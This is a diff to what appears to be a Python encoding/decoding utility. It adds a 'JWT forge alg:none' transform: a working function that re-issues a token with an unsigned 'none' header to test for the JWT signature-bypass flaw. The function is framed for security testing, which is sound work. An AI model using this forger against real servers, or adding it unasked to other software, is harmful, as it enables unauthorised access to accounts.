@@ -93,6 +93,22 @@ def _jwt_decode(s: str) -> str:
     return json.dumps(out, indent=2, ensure_ascii=False) + ("\n\n" + "\n".join(d["notes"]) if d["notes"] else "")
 
 
+def jwt_forge_none(token: str) -> str:
+    """Offensive helper: re-issue a JWT with alg:none and an empty signature, keeping the original payload — to
+    test whether a server accepts unsigned tokens (JWT 'none' auth bypass). Returns header.payload. (trailing dot)."""
+    parts = token.strip().split(".")
+    if len(parts) < 2:
+        return "[error] not a JWT (need at least header.payload)"
+    try:
+        pad = parts[1] + "=" * (-len(parts[1]) % 4)
+        payload = json.loads(base64.urlsafe_b64decode(pad))
+    except (binascii.Error, ValueError, UnicodeDecodeError):
+        return "[error] payload is not valid base64url JSON"
+    h = base64.urlsafe_b64encode(json.dumps({"alg": "none", "typ": "JWT"}).encode()).decode().rstrip("=")
+    p = base64.urlsafe_b64encode(json.dumps(payload, separators=(",", ":")).encode()).decode().rstrip("=")
+    return f"{h}.{p}."
+
+
 def _b32_decode(s: str) -> str:
     t = re.sub(r"\s+", "", s).upper()
     t += "=" * (-len(t) % 8)             # base32 is padded to a multiple of 8 chars
@@ -143,6 +159,7 @@ TRANSFORMS = {
     "JSON pretty-print": _json_pretty,
     "JSON minify": _json_min,
     "JWT decode": _jwt_decode,
+    "JWT forge alg:none": jwt_forge_none,
     "Gzip decompress (base64 in)": _gunzip,
     "Zlib/Deflate decompress (base64 in)": _inflate,
 }
